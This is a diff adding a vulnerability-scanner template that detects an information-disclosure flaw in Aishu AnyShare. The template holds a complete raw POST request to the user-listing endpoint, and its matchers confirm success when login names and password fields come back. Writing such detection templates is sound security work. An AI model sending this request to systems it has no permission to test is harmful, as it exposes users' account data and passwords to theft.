@@ -1,0 +1,27 @@
+id: aishu-anyshare-info-exposure
+info:
+  name: Aishu AnyShare - Information Disclosure
+  severity: high
+  tags:
+  - aishu-anyshare
+  - info-leak
+  - disclosure
+  - vuln
+requests:
+- raw:
+  - 'POST /api/ShareMgnt/Usrm_GetAllUsers HTTP/1.1
+
+    Host: {{Hostname}}
+
+
+    [1,100]
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(body, "directDeptInfo\":", "loginName\":", "password\":", "createTime\":")
+    - contains(content_type, "application/json")
+    - status_code == 200
+    condition: and
